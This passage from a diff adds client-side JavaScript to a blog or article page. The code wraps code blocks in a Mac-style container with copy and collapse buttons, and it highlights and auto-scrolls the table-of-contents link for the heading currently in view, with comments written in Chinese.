+                    macContainer.classList.toggle('collapsed');
+                };
+                toggleBtn.addEventListener('click', (e) => {
+                    e.stopPropagation();
+                    toggleHandler();
+                });
+                // 如果你想点击代码块的标题栏进行代码块折叠，就取消下面一行代码的注释
+                // headerElement.addEventListener('click', toggleHandler);
+
+                // 组装
+                headerActions.appendChild(copyBtn);
+                headerActions.appendChild(toggleBtn);
+                headerElement.appendChild(headerLeft);
+                headerElement.appendChild(headerActions);
+
+                const codeBody = document.createElement('div');
+                codeBody.className = 'mac-code-body';
+
+                const parent = pre.parentNode;
+                parent.insertBefore(macContainer, pre);
+                codeBody.appendChild(pre);
+
+                macContainer.appendChild(headerElement);
+                macContainer.appendChild(codeBody);
+            });
+
+
+            // 激活TOC
+            // --- 4. 目录激活状态逻辑 (TOC Active State) ---
+
+            // 1. 获取所有待观察的标题元素（H2 和 H3）
+            const articleHeadings = document.querySelectorAll('.article-content h2, .article-content h3 ,.article-content h4');
+            // 2. 获取所有目录链接
+            const tocLinks = document.querySelectorAll('#toc a');
+
+            // 【重要变量】用来存储当前激活的标题 ID，初始化为文章的第一个标题 ID (如果存在)
+            let currentActiveId = articleHeadings.length > 0 && articleHeadings[0].id ? articleHeadings[0].id : null;
+            if (currentActiveId) {
+                // 首次加载时，默认激活第一个链接
+                document.querySelector(`.toc-link[href="#${currentActiveId}"]`)?.classList.add('active');
+            }
+
+
+            // Intersection Observer 配置 (保持不变，或使用更通用的配置)
+            const observerOptions = {
+                root: null,
+                // 【关键配置】顶部偏移留给导航栏（-80px），底部偏移设置为 -70% 或 -80%
+                rootMargin: '-80px 0px -70% 0px',
+                threshold: 0
+            };
+
+            const observerCallback = (entries) => {
+
+                entries.forEach(entry => {
+                    if (entry.isIntersecting) {
+
+                        if (entry.target.id !== currentActiveId) {
+
+                            // 1. 清除旧状态
+                            if (currentActiveId) {
+                                document.querySelector(`.toc-link[href="#${currentActiveId}"]`)?.classList.remove('active');
+                            }
+
+                            // 2. 设置新状态
+                            currentActiveId = entry.target.id;
+                            const activeLink = document.querySelector(`.toc-link[href="#${currentActiveId}"]`);
+
+                            if (activeLink) {
+                                activeLink.classList.add('active');
+
+                                // 3. 【新增核心功能】：让激活的链接自动滚动到目录中间
+                                activeLink.scrollIntoView({
+                                    behavior: 'smooth', // 平滑滚动
+                                    block: 'center'     // 【关键】将元素对齐到其父容器的中心
+                                });
+                            }
+                        }
+                    }
+                });
+            };
+
+            // ... 创建并启动观察器 (保持不变)
+            const observer = new IntersectionObserver(observerCallback, observerOptions);
+            articleHeadings.forEach(heading => {
+                if (heading.id) {
+                    observer.observe(heading);
+                }
+            });
+
+        });
+    </script>
+</body>
+
+</html>
